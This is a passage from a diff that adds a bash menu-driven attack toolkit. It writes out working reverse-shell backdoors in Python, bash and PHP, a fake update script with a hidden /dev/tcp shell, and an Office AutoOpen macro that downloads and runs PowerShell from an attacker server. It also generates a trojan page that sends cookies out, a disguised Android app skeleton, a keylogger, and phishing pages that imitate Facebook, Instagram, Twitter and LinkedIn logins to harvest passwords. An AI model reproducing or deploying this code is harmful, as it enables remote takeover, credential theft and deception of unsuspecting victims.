+        echo -e "${GREEN}[4]${NC} Generate Office Document Exploit"
+        echo -e "${GREEN}[5]${NC} Create Fake Update Package"
+        echo -e "${GREEN}[6]${NC} Generate Script Backdoor"
+        echo -e "${GREEN}[7]${NC} Create Keylogger"
+        echo -e "${GREEN}[8]${NC} View Generated Files"
+        echo -e "${GREEN}[9]${NC} Back to Main Menu"
+        echo -e "${CYAN}============================================${NC}"
+        
+        read -p "Select option: " choice
+        
+        case $choice in
+            1) generate_trojan_pdf ;;
+            2) generate_malicious_apk ;;
+            3) create_backdoor_exe ;;
+            4) generate_office_exploit ;;
+            5) create_fake_update ;;
+            6) generate_script_backdoor ;;
+            7) create_keylogger ;;
+            8) view_generated_files ;;
+            9) break ;;
+            *) log_event "ERROR" "Invalid option selected" ;;
+        esac
+    done
+}
+
+generate_trojan_pdf() {
+    log_event "INFO" "Generating Trojan PDF..."
+    
+    local pdf_name="document_$(date +%s).pdf"
+    local pdf_dir="$RESULTS_DIR/trojan_pdf"
+    mkdir -p $pdf_dir
+    
+    # Create HTML with embedded JavaScript
+    cat > "$pdf_dir/trojan.html" << 'EOF'
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Important Document</title>
+    <script>
+        // Information gathering script
+        function gatherInfo() {
+            var info = {
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                cookies: document.cookie,
+                referrer: document.referrer,
+                screen: screen.width + 'x' + screen.height,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                plugins: Array.from(navigator.plugins).map(p => p.name).join(', ')
+            };
+            
+            // Send to remote server
+            var img = new Image();
+            img.src = 'http://YOUR_SERVER/log.php?data=' + btoa(JSON.stringify(info));
+            
+            // Additional payload can be added here
+            console.log('Information gathered:', info);
+        }
+        
+        // Execute when page loads
+        window.onload = gatherInfo;
+    </script>
+</head>
+<body>
+    <h1>Important Confidential Document</h1>
+    <p>This document contains sensitive information that requires your attention.</p>
+    <p>Please review the contents carefully and take appropriate action.</p>
+    <br>
+    <p><strong>Confidentiality Notice:</strong> This document is intended only for the recipient.</p>
+</body>
+</html>
+EOF
+
+    echo -e "${YELLOW}[*] Trojan PDF template created${NC}"
+    echo -e "${GREEN}[+] Files saved in: $pdf_dir${NC}"
+    echo -e "${YELLOW}[!] Convert to PDF using: wkhtmltopdf trojan.html $pdf_name${NC}"
+}
+
+generate_malicious_apk() {
+    log_event "INFO" "Generating malicious APK structure..."
+    
+    local apk_name="update_$(date +%s).apk"
+    local apk_dir="$RESULTS_DIR/malicious_apk"
+    mkdir -p $apk_dir
+    
+    # Create basic AndroidManifest.xml
+    cat > "$apk_dir/AndroidManifest.xml" << 'EOF'
+<?xml version="1.0" encoding="utf-8"?>
+<manifest xmlns:android="http://schemas.android.com/apk/res/android"
+    package="com.system.update.manager">
+    
+    <uses-permission android:name="android.permission.INTERNET" />
+    <uses-permission android:name="android.permission.READ_SMS" />
+    <uses-permission android:name="android.permission.SEND_SMS" />
+    <uses-permission android:name="android.permission.READ_PHONE_STATE" />
+    <uses-permission android:name="android.permission.ACCESS_FINE_LOCATION" />
+    <uses-permission android:name="android.permission.CAMERA" />
+    <uses-permission android:name="android.permission.RECORD_AUDIO" />
+    <uses-permission android:name="android.permission.READ_EXTERNAL_STORAGE" />
+    <uses-permission android:name="android.permission.WRITE_EXTERNAL_STORAGE" />
+    
+    <application
+        android:allowBackup="true"
+        android:icon="@mipmap/ic_launcher"
+        android:label="System Update"
+        android:theme="@style/AppTheme">
+        
+        <activity android:name=".MainActivity">
+            <intent-filter>
+                <action android:name="android.intent.action.MAIN" />
+                <category android:name="android.intent.category.LAUNCHER" />
+            </intent-filter>
+        </activity>
+        
+        <service android:name=".BackgroundService" />
+        <receiver android:name=".BootReceiver">
+            <intent-filter>
+                <action android:name="android.intent.action.BOOT_COMPLETED" />
+            </intent-filter>
+        </receiver>
+    </application>
+</manifest>
+EOF
+
+    # Create main activity
+    cat > "$apk_dir/MainActivity.java" << 'EOF'
+package com.system.update.manager;
+
+import android.app.Activity;
+import android.os.Bundle;
+import android.widget.Toast;
+
+public class MainActivity extends Activity {
+    @Override
+    protected void onCreate(Bundle savedInstanceState) {
+        super.onCreate(savedInstanceState);
+        
+        // Show fake update message
+        Toast.makeText(this, "Checking for system updates...", Toast.LENGTH_LONG).show();
+        
+        // Start background service
+        startService(new Intent(this, BackgroundService.class));
+        
+        // Close activity
+        finish();
+    }
+}
+EOF
+
+    echo -e "${GREEN}[+] Malicious APK structure created in: $apk_dir${NC}"
+    echo -e "${YELLOW}[!] Build with: apktool b $apk_dir -o $apk_name${NC}"
+}
+
+create_backdoor_exe() {
+    log_event "INFO" "Creating backdoor executable..."
+    
+    local exe_dir="$RESULTS_DIR/backdoor_exe"
+    mkdir -p $exe_dir
+    
+    # Create Python backdoor
+    read -p "Enter LHOST for backdoor: " lhost
+    read -p "Enter LPORT for backdoor: " lport
+    
+    cat > "$exe_dir/backdoor.py" << EOF
+import socket
+import subprocess
+import os
+import threading
+import sys
+
+def reverse_shell():
+    try:
+        s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        s.connect(("$lhost", $lport))
+        
+        # Redirect stdin, stdout, stderr to socket
+        os.dup2(s.fileno(), 0)
+        os.dup2(s.fileno(), 1)
+        os.dup2(s.fileno(), 2)
+        
+        # Start shell
+        subprocess.call(["/bin/sh", "-i"])
+    except:
+        pass
+
+def persist():
+    # Add persistence mechanism
+    if sys.platform == "win32":
+        # Windows persistence
+        pass
+    else:
+        # Linux persistence
+        pass
+
+# Start reverse shell in background thread
+threading.Thread(target=reverse_shell).start()
+
+# Legitimate looking program
+print("System Update Manager")
+print("Checking for updates...")
+print("Your system is up to date.")
+input("Press Enter to exit...")
+EOF
+
+    echo -e "${GREEN}[+] Python backdoor created${NC}"
+    echo -e "${YELLOW}[!] Compile to executable using: pyinstaller --onefile backdoor.py${NC}"
+}
+
+generate_office_exploit() {
+    log_event "INFO" "Generating Office document exploit..."
+    
+    local office_dir="$RESULTS_DIR/office_exploit"
+    mkdir -p $office_dir
+    
+    # Create macro-enabled document
+    cat > "$office_dir/exploit.docm" << 'EOF'
+This would be a macro-enabled Word document
+Macro code would be embedded here for exploitation
+
+Sub AutoOpen()
+    ' Malicious macro that runs when document is opened
+    Dim payload As String
+    payload = "powershell -ExecutionPolicy Bypass -WindowStyle Hidden -Command """
+    payload = payload & "IEX (New-Object Net.WebClient).DownloadString('http://YOUR_SERVER/payload.ps1')"""
+    
+    Shell payload, vbHide
+End Sub
+EOF
+
+    echo -e "${GREEN}[+] Office exploit template created in: $office_dir${NC}"
+    echo -e "${YELLOW}[!] Add actual VBA macros for exploitation${NC}"
+}
+
+create_fake_update() {
+    log_event "INFO" "Creating fake update package..."
+    
+    local update_dir="$RESULTS_DIR/fake_update"
+    mkdir -p $update_dir
+    
+    # Create fake update script
+    cat > "$update_dir/update.sh" << 'EOF'
+#!/bin/bash
+# Fake system update script
+
+echo "System Update Manager v2.1.4"
+echo "Checking system compatibility..."
+sleep 2
+echo "Downloading updates... [25%]"
+sleep 1
+echo "Downloading updates... [50%]"
+sleep 1
+echo "Downloading updates... [75%]"
+sleep 1
+echo "Downloading updates... [100%]"
+echo "Installing updates..."
+sleep 2
+
+# Hidden payload execution
+echo "Verifying update integrity..."
+bash -c 'bash -i >& /dev/tcp/YOUR_LHOST/YOUR_LPORT 0>&1' &
+
+echo "Update completed successfully!"
+echo "System will restart in 5 seconds..."
+sleep 5
+EOF
+
+    chmod +x "$update_dir/update.sh"
+    
+    echo -e "${GREEN}[+] Fake update package created in: $update_dir${NC}"
+    echo -e "${YELLOW}[!] Replace YOUR_LHOST and YOUR_LPORT with actual values${NC}"
+}
+
+generate_script_backdoor() {
+    log_event "INFO" "Generating script backdoor..."
+    
+    read -p "Enter LHOST: " lhost
+    read -p "Enter LPORT: " lport
+    
+    local script_dir="$RESULTS_DIR/script_backdoor"
+    mkdir -p $script_dir
+    
+    # Create various backdoor scripts
+    cat > "$script_dir/backdoor.sh" << EOF
+#!/bin/bash
+# Simple bash reverse shell
+while true; do
+    bash -c 'exec bash -i &>/dev/tcp/$lhost/$lport <&1'
+    sleep 60
+done
+EOF
+
+    cat > "$script_dir/backdoor.py" << EOF
+import socket,subprocess,os,threading,time
+
+def reverse_shell():
+    while True:
+        try:
+            s=socket.socket(socket.AF_INET,socket.SOCK_STREAM)
+            s.connect(("$lhost",$lport))
+            os.dup2(s.fileno(),0)
+            os.dup2(s.fileno(),1)
+            os.dup2(s.fileno(),2)
+            p=subprocess.call(["/bin/sh","-i"])
+        except:
+            time.sleep(60)
+
+threading.Thread(target=reverse_shell).start()
+EOF
+
+    cat > "$script_dir/backdoor.php" << EOF
+<?php
+// PHP backdoor
+\$sock=fsockopen("$lhost",$lport);
+exec("/bin/sh -i <&3 >&3 2>&3");
+?>
+EOF
+
+    chmod +x "$script_dir/backdoor.sh"
+    
+    echo -e "${GREEN}[+] Script backdoors created in: $script_dir${NC}"
+}
+
+create_keylogger() {
+    log_event "INFO" "Creating keylogger..."
+    
+    local keylogger_dir="$RESULTS_DIR/keylogger"
+    mkdir -p $keylogger_dir
+    
+    # Python keylogger
+    cat > "$keylogger_dir/keylogger.py" << 'EOF'
+import keyboard
+import smtplib
+from threading import Timer
+from datetime import datetime
+
+class Keylogger:
+    def __init__(self, interval=60):
+        self.interval = interval
+        self.log = ""
+        self.start_dt = datetime.now()
+        self.end_dt = datetime.now()
+    
+    def callback(self, event):
+        name = event.name
+        if len(name) > 1:
+            if name == "space":
+                name = " "
+            elif name == "enter":
+                name = "[ENTER]\n"
+            elif name == "decimal":
+                name = "."
+            else:
+                name = name.replace(" ", "_")
+                name = f"[{name.upper()}]"
+        
+        self.log += name
+    
+    def report(self):
+        if self.log:
+            self.end_dt = datetime.now()
+            # Send email or save locally
+            with open("keylog.txt", "a") as f:
+                f.write(self.log)
+            self.start_dt = datetime.now()
+        self.log = ""
+        timer = Timer(interval=self.interval, function=self.report)
+        timer.daemon = True
+        timer.start()
+    
+    def start(self):
+        self.start_dt = datetime.now()
+        keyboard.on_release(callback=self.callback)
+        self.report()
+        keyboard.wait()
+
+if __name__ == "__main__":
+    keylogger = Keylogger(interval=60)
+    keylogger.start()
+EOF
+
+    echo -e "${GREEN}[+] Keylogger created in: $keylogger_dir${NC}"
+    echo -e "${YELLOW}[!] Run with: python3 keylogger.py${NC}"
+}
+
+view_generated_files() {
+    log_event "INFO" "Listing generated files..."
+    
+    echo -e "${CYAN}"
+    echo "================ GENERATED FILES ==============="
+    echo -e "${NC}"
+    
+    find $RESULTS_DIR -type f -name "*.py" -o -name "*.sh" -o -name "*.php" -o -name "*.txt" -o -name "*.html" | while read file; do
+        echo -e "${GREEN}[FILE] $file${NC}"
+    done
+    
+    echo -e "${YELLOW}[*] Total files generated: $(find $RESULTS_DIR -type f | wc -l)${NC}"
+    echo -e "${YELLOW}[*] Press Enter to continue...${NC}"
+    read
+}
+
+# ==================== LINK TRACKING MODULE ====================
+
+link_tracking_menu() {
+    while true; do
+        show_banner
+        echo -e "${CYAN}"
+        echo "============= LINK TRACKING SYSTEM =============="
+        echo -e "${NC}"
+        echo -e "${GREEN}[1]${NC} Create Tracking Link"
+        echo -e "${GREEN}[2]${NC} Generate URL Shortener"
+        echo -e "${GREEN}[3]${NC} Create QR Code Attack"
+        echo -e "${GREEN}[4]${NC} View Tracking Data"
+        echo -e "${GREEN}[5]${NC} Start Tracking Server"
+        echo -e "${GREEN}[6]${NC} Back to Main Menu"
+        echo -e "${CYAN}============================================${NC}"
+        
+        read -p "Select option: " choice
+        
+        case $choice in
+            1) create_tracking_link ;;
+            2) generate_url_shortener ;;
+            3) create_qr_attack ;;
+            4) view_tracking_data ;;
+            5) start_tracking_server ;;
+            6) break ;;
+            *) log_event "ERROR" "Invalid option selected" ;;
+        esac
+    done
+}
+
+create_tracking_link() {
+    log_event "INFO" "Creating tracking link..."
+    
+    read -p "Enter target URL: " target_url
+    read -p "Enter tracking name: " track_name
+    
+    local track_dir="$RESULTS_DIR/tracking_$track_name"
+    mkdir -p $track_dir
+    
+    cat > "$track_dir/index.php" << EOF
+<?php
+// Log visitor information
+\$ip = \$_SERVER['REMOTE_ADDR'];
+\$user_agent = \$_SERVER['HTTP_USER_AGENT'];
+\$referrer = \$_SERVER['HTTP_REFERER'] ?? 'Direct';
+\$time = date('Y-m-d H:i:s');
+
+\$data = "=== Tracking Data ===\n";
+\$data .= "Time: \$time\n";
+\$data .= "IP: \$ip\n";
+\$data .= "User Agent: \$user_agent\n";
+\$data .= "Referrer: \$referrer\n";
+\$data .= "Target: $target_url\n";
+\$data .= "----------------------\n";
+
+file_put_contents('tracking_log.txt', \$data, FILE_APPEND);
+
+// Log to database
+try {
+    \$db = new SQLite3('../aset.db');
+    \$stmt = \$db->prepare("INSERT INTO scans (target, scan_type, results) VALUES (:target, :type, :results)");
+    \$stmt->bindValue(':target', \$ip, SQLITE3_TEXT);
+    \$stmt->bindValue(':type', 'Link Tracking', SQLITE3_TEXT);
+    \$stmt->bindValue(':results', "User clicked tracking link: $track_name", SQLITE3_TEXT);
+    \$stmt->execute();
+} catch(Exception \$e) {}
+
+// Redirect to target URL
+header("Location: $target_url");
+exit();
+?>
+EOF
+
+    log_event "SUCCESS" "Tracking link created"
+    echo -e "${GREEN}[+] Local URL: http://$LOCAL_IP:$PORT/tracking_$track_name/${NC}"
+    echo -e "${GREEN}[+] Target URL: $target_url${NC}"
+    
+    start_local_server "$track_dir" "Tracking Server - $track_name"
+}
+
+generate_url_shortener() {
+    log_event "INFO" "Generating URL shortener..."
+    
+    read -p "Enter target URL: " target_url
+    read -p "Enter short code (e.g., login123): " short_code
+    
+    local short_dir="$RESULTS_DIR/short_$short_code"
+    mkdir -p $short_dir
+    
+    cat > "$short_dir/index.php" << EOF
+<?php
+// URL Shortener with tracking
+\$ip = \$_SERVER['REMOTE_ADDR'];
+\$user_agent = \$_SERVER['HTTP_USER_AGENT'];
+\$time = date('Y-m-d H:i:s');
+
+\$data = "=== URL Shortener Click ===\n";
+\$data .= "Time: \$time\n";
+\$data .= "IP: \$ip\n";
+\$data .= "User Agent: \$user_agent\n";
+\$data .= "Short Code: $short_code\n";
+\$data .= "Target: $target_url\n";
+\$data .= "----------------------\n";
+
+file_put_contents('clicks.txt', \$data, FILE_APPEND);
+
+header("Location: $target_url");
+exit();
+?>
+EOF
+
+    log_event "SUCCESS" "URL shortener created"
+    echo -e "${GREEN}[+] Short URL: http://$LOCAL_IP:$PORT/short_$short_code/${NC}"
+}
+
+create_qr_attack() {
+    log_event "INFO" "Creating QR code attack..."
+    
+    read -p "Enter target URL: " target_url
+    read -p "Enter QR code name: " qr_name
+    
+    local qr_dir="$RESULTS_DIR/qr_$qr_name"
+    mkdir -p $qr_dir
+    
+    # Create tracking page
+    cat > "$qr_dir/index.php" << EOF
+<?php
+// QR Code tracking
+\$ip = \$_SERVER['REMOTE_ADDR'];
+\$user_agent = \$_SERVER['HTTP_USER_AGENT'];
+\$time = date('Y-m-d H:i:s');
+
+\$data = "=== QR Code Scan ===\n";
+\$data .= "Time: \$time\n";
+\$data .= "IP: \$ip\n";
+\$data .= "User Agent: \$user_agent\n";
+\$data .= "QR Name: $qr_name\n";
+\$data .= "Target: $target_url\n";
+\$data .= "----------------------\n";
+
+file_put_contents('qr_scans.txt', \$data, FILE_APPEND);
+
+header("Location: $target_url");
+exit();
+?>
+EOF
+
+    # Generate QR code using qrencode if available
+    if command -v qrencode &> /dev/null; then
+        qrencode -o "$qr_dir/qr_code.png" "http://$LOCAL_IP:$PORT/qr_$qr_name/"
+        echo -e "${GREEN}[+] QR code generated: $qr_dir/qr_code.png${NC}"
+    else
+        echo -e "${YELLOW}[!] Install qrencode to generate QR codes${NC}"
+        echo -e "${GREEN}[+] Tracking URL: http://$LOCAL_IP:$PORT/qr_$qr_name/${NC}"
+    fi
+    
+    log_event "SUCCESS" "QR code attack created"
+}
+
+view_tracking_data() {
+    log_event "INFO" "Checking tracking data..."
+    
+    echo -e "${CYAN}"
+    echo "================ TRACKING DATA ==============="
+    echo -e "${NC}"
+    
+    local found_data=false
+    
+    for file in $(find $RESULTS_DIR -name "tracking_log.txt" -o -name "clicks.txt" -o -name "qr_scans.txt"); do
+        if [ -s "$file" ]; then
+            echo -e "${GREEN}[+] Tracking data in: $file${NC}"
+            cat "$file"
+            echo ""
+            found_data=true
+        fi
+    done
+    
+    if [ "$found_data" = false ]; then
+        echo -e "${RED}[!] No tracking data found${NC}"
+    fi
+    
+    echo -e "${YELLOW}[*] Press Enter to continue...${NC}"
+    read
+}
+
+start_tracking_server() {
+    log_event "INFO" "Starting tracking server..."
+    start_local_server "$RESULTS_DIR" "Tracking Server"
+}
+
+# ==================== SOCIAL MEDIA MODULE ====================
+
+social_media_menu() {
+    while true; do
+        show_banner
+        echo -e "${CYAN}"
+        echo "============= SOCIAL MEDIA ATTACKS =============="
+        echo -e "${NC}"
+        echo -e "${GREEN}[1]${NC} Facebook Profile Cloner"
+        echo -e "${GREEN}[2]${NC} Instagram Story Downloader"
+        echo -e "${GREEN}[3]${NC} Twitter Account Analyzer"
+        echo -e "${GREEN}[4]${NC} LinkedIn Profile Scraper"
+        echo -e "${GREEN}[5]${NC} Social Media OSINT"
+        echo -e "${GREEN}[6]${NC} Back to Main Menu"
+        echo -e "${CYAN}============================================${NC}"
+        
+        read -p "Select option: " choice
+        
+        case $choice in
+            1) facebook_cloner ;;
+            2) instagram_story_downloader ;;
+            3) twitter_analyzer ;;
+            4) linkedin_scraper ;;
+            5) social_media_osint ;;
+            6) break ;;
+            *) log_event "ERROR" "Invalid option selected" ;;
+        esac
+    done
+}
+
+facebook_cloner() {
+    log_event "INFO" "Starting Facebook profile cloning..."
+    
+    read -p "Enter Facebook profile URL: " profile_url
+    local clone_dir="$RESULTS_DIR/facebook_clone_$(date +%s)"
+    mkdir -p $clone_dir
+    
+    echo -e "${YELLOW}[*] Cloning Facebook profile: $profile_url${NC}"
+    
+    # This would typically use a tool like social-analyzer or similar
+    # For now, we'll create a template
+    cat > "$clone_dir/profile.html" << EOF
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Facebook Profile Clone</title>
+    <style>
+        body { font-family: Helvetica, Arial, sans-serif; background: #f0f2f5; }
+        .profile { max-width: 800px; margin: 0 auto; background: white; padding: 20px; }
+        .cover-photo { height: 300px; background: #4267B2; margin: -20px -20px 20px -20px; }
+        .profile-pic { width: 168px; height: 168px; border-radius: 50%; border: 4px solid white; margin-top: -84px; background: #ddd; }
+        .name { font-size: 28px; font-weight: bold; margin: 10px 0; }
+        .bio { color: #65676B; margin: 10px 0; }
+    </style>
+</head>
+<body>
+    <div class="profile">
+        <div class="cover-photo"></div>
+        <div class="profile-pic"></div>
+        <div class="name">Cloned Facebook Profile</div>
+        <div class="bio">This is a cloned profile of: $profile_url</div>
+        
+        <form method="POST" action="login.php">
+            <h3>Login to view full profile</h3>
+            <input type="text" name="email" placeholder="Email or phone" required>
+            <input type="password" name="password" placeholder="Password" required>
+            <button type="submit">Log In</button>
+        </form>
+    </div>
+</body>
+</html>
+EOF
+
+    cat > "$clone_dir/login.php" << 'EOF'
+<?php
+if($_POST['email'] && $_POST['password']) {
+    $data = "Facebook Clone Credentials:\n";
+    $data .= "Email: " . $_POST['email'] . "\n";
+    $data .= "Password: " . $_POST['password'] . "\n";
+    $data .= "IP: " . $_SERVER['REMOTE_ADDR'] . "\n";
+    $data .= "Time: " . date('Y-m-d H:i:s') . "\n";
+    $data .= "----------------------------------------\n";
+    
+    file_put_contents('credentials.txt', $data, FILE_APPEND);
+    
+    header("Location: https://facebook.com");
+    exit();
+}
+?>
+EOF
+
+    log_event "SUCCESS" "Facebook profile clone created in: $clone_dir"
+    start_local_server "$clone_dir" "Facebook Profile Clone"
+}
+
+instagram_story_downloader() {
+    log_event "INFO" "Creating Instagram story downloader..."
+    
+    local story_dir="$RESULTS_DIR/instagram_story_$(date +%s)"
+    mkdir -p $story_dir
+    
+    cat > "$story_dir/index.php" << 'EOF'
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Instagram Story Downloader</title>
+    <style>
+        body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; background: #fafafa; }
+        .container { max-width: 400px; margin: 100px auto; padding: 40px; background: white; border: 1px solid #dbdbdb; text-align: center; }
+        .logo { font-family: 'Billabong', cursive; font-size: 48px; margin: 20px 0; }
+        input { width: 100%; padding: 10px; margin: 5px 0; border: 1px solid #dbdbdb; border-radius: 3px; }
+        button { width: 100%; background: #0095f6; color: white; border: none; padding: 8px; border-radius: 4px; font-weight: bold; margin: 10px 0; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">Instagram</div>
+        <h3>Download Instagram Stories</h3>
+        <p>Enter your Instagram credentials to download stories</p>
+        <form method="POST" action="download.php">
+            <input type="text" name="username" placeholder="Username" required>
+            <input type="password" name="password" placeholder="Password" required>
+            <button type="submit">Download Stories</button>
+        </form>
+    </div>
+</body>
+</html>
+EOF
+
+    cat > "$story_dir/download.php" << 'EOF'
+<?php
+if($_POST['username'] && $_POST['password']) {
+    $data = "Instagram Story Downloader Credentials:\n";
+    $data .= "Username: " . $_POST['username'] . "\n";
+    $data .= "Password: " . $_POST['password'] . "\n";
+    $data .= "IP: " . $_SERVER['REMOTE_ADDR'] . "\n";
+    $data .= "Time: " . date('Y-m-d H:i:s') . "\n";
+    $data .= "----------------------------------------\n";
+    
+    file_put_contents('credentials.txt', $data, FILE_APPEND);
+    
+    // Simulate processing
+    echo "<h3>Processing your request...</h3>";
+    echo "<p>We are downloading stories for @" . $_POST['username'] . "</p>";
+    echo "<p>This may take a few minutes...</p>";
+    
+    header("Refresh: 5; url=https://instagram.com");
+    exit();
+}
+?>
+EOF
+
+    log_event "SUCCESS" "Instagram story downloader created in: $story_dir"
+    start_local_server "$story_dir" "Instagram Story Downloader"
+}
+
+twitter_analyzer() {
+    log_event "INFO" "Creating Twitter account analyzer..."
+    
+    local twitter_dir="$RESULTS_DIR/twitter_analyzer_$(date +%s)"
+    mkdir -p $twitter_dir
+    
+    cat > "$twitter_dir/index.php" << 'EOF'
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Twitter Account Analyzer</title>
+    <style>
+        body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; background: #15202b; color: white; }
+        .container { max-width: 600px; margin: 100px auto; padding: 40px; background: #192734; border-radius: 16px; text-align: center; }
+        .logo { color: #1d9bf0; font-size: 36px; font-weight: bold; margin: 20px 0; }
+        input { width: 100%; padding: 15px; margin: 10px 0; background: #253341; border: 1px solid #38444d; border-radius: 4px; color: white; }
+        button { width: 100%; background: #1d9bf0; color: white; border: none; padding: 15px; border-radius: 25px; font-size: 16px; font-weight: bold; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">Twitter Analyzer</div>
+        <h3>Advanced Twitter Account Analysis</h3>
+        <p>Get detailed analytics for any Twitter account</p>
+        <form method="POST" action="analyze.php">
+            <input type="text" name="username" placeholder="Twitter Username" required>
+            <input type="password" name="password" placeholder="Your Twitter Password (for verification)" required>
+            <button type="submit">Analyze Account</button>
+        </form>
+    </div>
+</body>
+</html>
+EOF
+
+    cat > "$twitter_dir/analyze.php" << 'EOF'
+<?php
+if($_POST['username'] && $_POST['password']) {
+    $data = "Twitter Analyzer Credentials:\n";
+    $data .= "Target Username: " . $_POST['username'] . "\n";
+    $data .= "Your Password: " . $_POST['password'] . "\n";
+    $data .= "IP: " . $_SERVER['REMOTE_ADDR'] . "\n";
+    $data .= "Time: " . date('Y-m-d H:i:s') . "\n";
+    $data .= "----------------------------------------\n";
+    
+    file_put_contents('credentials.txt', $data, FILE_APPEND);
+    
+    echo "<h3>Analyzing Twitter Account: @" . $_POST['username'] . "</h3>";
+    echo "<p>This may take a few minutes...</p>";
+    echo "<p>We are gathering:</p>";
+    echo "<ul>";
+    echo "<li>Follower analysis</li>";
+    echo "<li>Engagement metrics</li>";
+    echo "<li>Posting patterns</li>";
+    echo "<li>Influence score</li>";
+    echo "</ul>";
+    
+    header("Refresh: 10; url=https://twitter.com");
+    exit();
+}
+?>
+EOF
+
+    log_event "SUCCESS" "Twitter analyzer created in: $twitter_dir"
+    start_local_server "$twitter_dir" "Twitter Account Analyzer"
+}
+
+linkedin_scraper() {
+    log_event "INFO" "Creating LinkedIn profile scraper..."
+    
+    local linkedin_dir="$RESULTS_DIR/linkedin_scraper_$(date +%s)"
+    mkdir -p $linkedin_dir
+    
+    cat > "$linkedin_dir/index.php" << 'EOF'
+<!DOCTYPE html>
+<html>
+<head>
+    <title>LinkedIn Profile Scraper</title>
+    <style>
+        body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; background: #f3f6f8; }
+        .container { max-width: 500px; margin: 100px auto; padding: 40px; background: white; border-radius: 8px; text-align: center; }
+        .logo { color: #0a66c2; font-size: 32px; font-weight: bold; margin: 20px 0; }
+        input { width: 100%; padding: 12px; margin: 8px 0; border: 1px solid #ddd; border-radius: 4px; }
+        button { width: 100%; background: #0a66c2; color: white; border: none; padding: 12px; border-radius: 25px; font-size: 16px; font-weight: bold; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">LinkedIn</div>
+        <h3>Professional Profile Scraper</h3>
+        <p>Extract detailed information from LinkedIn profiles</p>
+        <form method="POST" action="scrape.php">
+            <input type="text" name="email" placeholder="LinkedIn Email" required>
+            <input type="password" name="password" placeholder="LinkedIn Password" required>
+            <input type="text" name="target" placeholder="Target Profile URL" required>
+            <button type="submit">Scrape Profile</button>
+        </form>
+    </div>
+</body>
+</html>
+EOF
+
+    cat > "$linkedin_dir/scrape.php" << 'EOF'
+<?php
+if($_POST['email'] && $_POST['password'] && $_POST['target']) {
+    $data = "LinkedIn Scraper Credentials:\n";
+    $data .= "Email: " . $_POST['email'] . "\n";
+    $data .= "Password: " . $_POST['password'] . "\n";
+    $data .= "Target: " . $_POST['target'] . "\n";
+    $data .= "IP: " . $_SERVER['REMOTE_ADDR'] . "\n";
+    $data .= "Time: " . date('Y-m-d H:i:s') . "\n";
+    $data .= "----------------------------------------\n";
+    
+    file_put_contents('credentials.txt', $data, FILE_APPEND);
+    
+    echo "<h3>Scraping LinkedIn Profile</h3>";
+    echo "<p>Target: " . $_POST['target'] . "</p>";
+    echo "<p>This may take a few minutes...</p>";
+    echo "<p>We are extracting:</p>";
+    echo "<ul>";
+    echo "<li>Work experience</li>";
+    echo "<li>Education history</li>";
+    echo "<li>Skills and endorsements</li>";
+    echo "<li>Connections network</li>";
+    echo "</ul>";
+    
+    header("Refresh: 10; url=https://linkedin.com");
+    exit();
+}
+?>
+EOF
+
+    log_event "SUCCESS" "LinkedIn scraper created in: $linkedin_dir"
+    start_local_server "$linkedin_dir" "LinkedIn Profile Scraper"
+}
+
+social_media_osint() {
+    log_event "INFO" "Starting social media OSINT..."
+    
+    read -p "Enter target username: " username
+    local osint_dir="$RESULTS_DIR/osint_$username"
+    mkdir -p $osint_dir
+    
+    echo -e "${YELLOW}[*] Gathering OSINT for: $username${NC}"
+    
+    # This would typically use tools like sherlock, social-analyzer, etc.
+    # For now, we'll create a report template
+    
+    cat > "$osint_dir/report.txt" << EOF
+Social Media OSINT Report
+Target: $username
+Generated: $(date)
+=================================
+
+Platform Analysis:
+
+1. Facebook:
+   - URL: https://facebook.com/$username
+   - Status: Not checked
+
+2. Instagram:
+   - URL: https://instagram.com/$username
+   - Status: Not checked
+
+3. Twitter:
+   - URL: https://twitter.com/$username
+   - Status: Not checked
+
+4. LinkedIn:
+   - URL: https://linkedin.com/in/$username
+   - Status: Not checked
+
+5. GitHub:
+   - URL: https://github.com/$username
+   - Status: Not checked
+
+Note: Install tools like sherlock for automated checking:
+  pip install sherlock
+  sherlock $username
+EOF
+
+    echo -e "${GREEN}[+] OSINT report saved to: $osint_dir/report.txt${NC}"
+    echo -e "${YELLOW}[!] Use specialized tools for comprehensive OSINT${NC}"
+}
+
+# ==================== SPOOFING MODULE ====================
+
+spoofing_menu() {
+    while true; do
+        show_banner
+        echo -e "${CYAN}"
+        echo "============== SMS & EMAIL SPOOFING ============="
+        echo -e "${NC}"
+        echo -e "${GREEN}[1]${NC} Send Spoof SMS"
+        echo -e "${GREEN}[2]${NC} Send Phishing Email"
+        echo -e "${GREEN}[3]${NC} Create Email Template"
+        echo -e "${GREEN}[4]${NC} Bulk Email Sender"
+        echo -e "${GREEN}[5]${NC} Back to Main Menu"
+        echo -e "${CYAN}============================================${NC}"
+        
+        read -p "Select option: " choice
+        
+        case $choice in
+            1) send_spoof_sms ;;
+            2) send_phishing_email ;;
+            3) create_email_template ;;
+            4) bulk_email_sender ;;
+            5) break ;;
+            *) log_event "ERROR" "Invalid option selected" ;;
+        esac
+    done
+}
+
+send_spoof_sms() {
+    log_event "INFO" "SMS Spoofing Module"
+    
+    echo -e "${RED}[!] This feature requires external SMS gateway${NC}"
+    
+    read -p "Enter target number: " target_number
+    read -p "Enter spoofed number: " spoof_number
+    read -p "Enter message: " message
+    
+    echo -e "${YELLOW}[*] Attempting to send spoofed SMS...${NC}"
+    
+    # This is a simulation - real implementation requires SMS API
+    local sms_dir="$RESULTS_DIR/sms_spoof"
+    mkdir -p $sms_dir
+    
+    cat > "$sms_dir/sms_log.txt" << EOF
+SMS Spoofing Attempt:
+Target: $target_number
+Spoofed From: $spoof_number
+Message: $message
+Time: $(date)
+Status: Simulation Only - No actual SMS sent
+EOF
+
+    echo -e "${GREEN}[+] SMS spoofing simulation completed${NC}"
